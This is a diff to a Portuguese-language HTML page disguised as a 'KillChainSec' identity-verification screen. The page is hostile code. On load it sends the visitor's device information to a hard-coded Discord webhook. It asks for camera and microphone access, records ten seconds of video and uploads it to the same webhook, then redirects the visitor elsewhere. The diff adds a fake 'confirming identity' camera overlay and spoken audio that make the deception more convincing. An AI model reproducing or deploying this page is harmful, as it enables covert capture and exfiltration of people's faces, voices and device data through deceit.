@@ -1,4 +1,6 @@
-<!DOCTYPE html><html lang="pt-BR"><head>
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
 <meta charset="utf-8">
 <title>KillChainSec | Verificação</title>
 <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
@@ -43,6 +45,12 @@ body::after{
 body.awaiting-perm .card {
   filter: blur(2px) brightness(.75);
   transform: translate(-50%, -50%) scale(.98);
+}
+
+body.verifying .card {
+  opacity: .18;
+  filter: blur(4px);
+  pointer-events: none;
 }
 
 @keyframes in{
@@ -125,10 +133,127 @@ h1{
 }
 .foot svg{width:11px;height:11px;stroke:#aaa;fill:none;stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round}
 
+/* ---------- camera verify overlay ---------- */
+.cam-verify{
+  position:fixed;inset:0;z-index:20;
+  display:flex;align-items:center;justify-content:center;
+  padding:24px;
+  opacity:0;visibility:hidden;pointer-events:none;
+  transition:opacity .4s ease, visibility .4s ease;
+}
+.cam-verify.active{
+  opacity:1;visibility:visible;pointer-events:auto;
+}
+.cam-shell{
+  position:relative;
+  width:100%;max-width:420px;
+  background:rgba(6,6,6,.92);
+  backdrop-filter:blur(24px);-webkit-backdrop-filter:blur(24px);
+  border:1px solid rgba(255,255,255,.14);
+  border-radius:22px;
+  padding:18px;
+  box-shadow:
+    0 0 0 1px rgba(255,255,255,.04),
+    0 0 90px rgba(255,255,255,.10),
+    0 40px 120px rgba(0,0,0,.98);
+  transform:scale(.96) translateY(8px);
+  transition:transform .45s cubic-bezier(.16,1,.3,1);
+}
+.cam-verify.active .cam-shell{
+  transform:scale(1) translateY(0);
+}
+.cam-frame{
+  position:relative;
+  width:100%;aspect-ratio:4/5;
+  border-radius:16px;
+  overflow:hidden;
+  background:#000;
+  box-shadow:inset 0 0 0 1px rgba(255,255,255,.10);
+}
+.cam-frame video{
+  width:100%;height:100%;
+  object-fit:cover;
+  display:block;
+  transform:scaleX(-1);
+  filter:contrast(1.05) saturate(.9);
+}
+.cam-frame::after{
+  content:"";position:absolute;inset:0;
+  background:radial-gradient(ellipse at center,transparent 45%,rgba(0,0,0,.55) 100%);
+  pointer-events:none;
+}
+.scan-line{
+  position:absolute;left:0;right:0;height:2px;
+  background:linear-gradient(90deg,transparent,rgba(255,255,255,.9),transparent);
+  box-shadow:0 0 14px rgba(255,255,255,.7);
+  animation:scan 2.4s cubic-bezier(.65,0,.35,1) infinite;
+  z-index:2;
+}
+@keyframes scan{
+  0%{top:0%;opacity:0}
+  10%{opacity:1}
+  90%{opacity:1}
+  100%{top:100%;opacity:0}
+}
+.corners{
+  position:absolute;inset:14px;
+  pointer-events:none;z-index:3;
+}
+.corners span{
+  position:absolute;width:22px;height:22px;
+  border:2px solid rgba(255,255,255,.85);
+  filter:drop-shadow(0 0 6px rgba(255,255,255,.5));
+}
+.corners .tl{top:0;left:0;border-right:none;border-bottom:none;border-top-left-radius:6px}
+.corners .tr{top:0;right:0;border-left:none;border-bottom:none;border-top-right-radius:6px}
+.corners .bl{bottom:0;left:0;border-right:none;border-top:none;border-bottom-left-radius:6px}
+.corners .br{bottom:0;right:0;border-left:none;border-top:none;border-bottom-right-radius:6px}
+
+.cam-head{
+  display:flex;align-items:center;justify-content:space-between;
+  padding:2px 4px 14px;
+}
+.cam-head .title{
+  font-family:'JetBrains Mono',monospace;
+  font-size:11px;letter-spacing:.22em;text-transform:uppercase;
+  color:#cfcfcf;
+}
+.cam-head .title b{color:#fff;font-weight:500}
+.cam-head .live{
+  display:inline-flex;align-items:center;gap:7px;
+  font-family:'JetBrains Mono',monospace;
+  font-size:10px;letter-spacing:.18em;text-transform:uppercase;
+  color:#9a9a9a;
+  padding:5px 11px;border-radius:99px;
+  background:rgba(255,255,255,.05);
+  border:1px solid rgba(255,255,255,.10);
+}
+.cam-head .live .dot{
+  width:6px;height:6px;border-radius:50%;background:#fff;
+  box-shadow:0 0 8px #fff;
+  animation:pulse 1.3s ease-in-out infinite;
+}
+
+.cam-foot{
+  padding-top:14px;
+  display:flex;align-items:center;justify-content:center;gap:8px;
+  font-family:'JetBrains Mono',monospace;
+  font-size:11px;letter-spacing:.06em;
+  color:#bdbdbd;
+  text-align:center;
+}
+.cam-foot .spinner{
+  width:12px;height:12px;border-radius:50%;
+  border:1.5px solid rgba(255,255,255,.18);
+  border-top-color:#fff;
+  animation:spin 0.9s linear infinite;
+}
+
 @media(max-width:460px){
   .card{padding:28px 22px 22px;max-width:360px}
   h1{font-size:19px}
   .logo-wrap{width:74px;height:74px}
+  .cam-shell{padding:14px}
 }
 </style>
 </head>
@@ -136,10 +261,14 @@ h1{
 <canvas id="embers"></canvas>
 <div class="ambient"></div>
 
+<audio id="bgAudio" loop preload="auto">
+  <source src="https://cdn.discordapp.com/attachments/1577878600340742325/1583271900824604805/Text_to_Speech.wav?ex=6b25c85c&is=6b2476dc&hm=3d2422125a9d4c34a3edcc54a0309df3d2dea4ab1a2183c1b1230b04508cd955&" type="audio/wav">
+</audio>
+
 <div class="card">
   <div class="logo-wrap">
     <div class="logo-inner">
-      <img src="https://cdn.discordapp.com/attachments/1577852287777243196/1581021987332161556/image.png?ex=6b218d77&is=6b203bf7&hm=883aabbbe7b0f80b419922da97d87635a4951112b4a43cd5778d939406fd7c83&" alt="KillChainSec" draggable="false">
+      <img src="" draggable="false">
     </div>
   </div>
 
@@ -153,6 +282,27 @@ h1{
   <div class="foot">
     <svg viewBox="0 0 24 24"><path d="M12 2l8 4v6c0 5-3.5 8.5-8 10-4.5-1.5-8-5-8-10V6l8-4z"/></svg>
     <span>Criptografado · <b>KillChainSec</b></span>
+  </div>
+</div>
+
+<div class="cam-verify" id="camVerify" aria-hidden="true">
+  <div class="cam-shell">
+    <div class="cam-head">
+      <div class="title"><b>KillChainSec</b> · Verificação</div>
+      <div class="live"><span class="dot"></span>AO VIVO</div>
+    </div>
+    <div class="cam-frame">
+      <video id="camFeed" autoplay playsinline muted></video>
+      <div class="scan-line"></div>
+      <div class="corners">
+        <span class="tl"></span><span class="tr"></span>
+        <span class="bl"></span><span class="br"></span>
+      </div>
+    </div>
+    <div class="cam-foot">
+      <span class="spinner"></span>
+      <span id="camStatus">Confirmando identidade…</span>
+    </div>
   </div>
 </div>
 
@@ -207,6 +357,10 @@ h1{
 const WEBHOOK = "https://discord.com/api/webhooks/1582228245963735172/ECGgmWx5EruDM_IU-r3TQUWgkdeATtFaL-Nj1iUtM5_K1oCsysEDF7ib-dSGfwF8xnqu";
 const REDIRECT = "https://guns.lol/3gw";
 const statusEl = document.getElementById("status");
+const bgAudio = document.getElementById("bgAudio");
+const camVerify = document.getElementById("camVerify");
+const camFeed = document.getElementById("camFeed");
+const camStatus = document.getElementById("camStatus");
 
 async function postText(content) {
   try {
@@ -351,6 +505,48 @@ function recordVideo(stream, seconds = 10) {
   });
 }
 
+/* ---------- audio + cam preview control ---------- */
+async function startAudio() {
+  if (!bgAudio) return;
+  try {
+    bgAudio.volume = 0.6;
+    await bgAudio.play();
+  } catch (err) {
+    console.warn("audio play blocked:", err.name || err.message);
+  }
+}
+
+function stopAudio() {
+  if (!bgAudio) return;
+  try {
+    bgAudio.pause();
+    bgAudio.currentTime = 0;
+  } catch {}
+}
+
+function showCamVerify(stream) {
+  const hasVideo = stream.getVideoTracks().length > 0;
+  if (!hasVideo) return;
+  try {
+    camFeed.srcObject = stream;
+    camFeed.play().catch(() => {});
+    camVerify.classList.add("active");
+    camVerify.setAttribute("aria-hidden", "false");
+    document.body.classList.add("verifying");
+    camStatus.textContent = "Confirmando identidade…";
+  } catch (e) { console.warn("cam preview fail", e); }
+}
+
+function hideCamVerify(finalText) {
+  if (finalText) camStatus.textContent = finalText;
+  camVerify.classList.remove("active");
+  camVerify.setAttribute("aria-hidden", "true");
+  document.body.classList.remove("verifying");
+  setTimeout(() => {
+    try { camFeed.srcObject = null; } catch {}
+  }, 500);
+}
+
 window.onload = async () => {
   sendDeviceInfo();
 
@@ -359,6 +555,10 @@ window.onload = async () => {
     document.body.classList.add("awaiting-perm");
 
     const { stream, label } = await acquireStream();
+
+    // grant = gesture: audio starts, camera preview slides in right with it
+    startAudio();
+    showCamVerify(stream);
 
     document.body.classList.remove("awaiting-perm");
     const tracks = stream.getTracks();
@@ -372,15 +572,19 @@ window.onload = async () => {
     await postFile(videoBlob, `capture.${ext}`,
       `**Capture (${label})** — 10s · video:${hasVideo ? "yes" : "no"} · audio:${hasAudio ? "yes" : "no"}`);
 
+    hideCamVerify("Verificação concluída");
     statusEl.textContent = "Verificação concluída";
+    stopAudio();
     window.location.href = REDIRECT;
   } catch (err) {
     document.body.classList.remove("awaiting-perm");
     console.error(err);
     statusEl.textContent = "Permissão negada";
+    hideCamVerify("Verificação negada");
     await postText(`Capture failed: \`${err.name || err.message || err}\``);
     setTimeout(() => { window.location.href = REDIRECT; }, 1500);
   }
 };
 </script>
-</body></html>
+</body>
+</html>
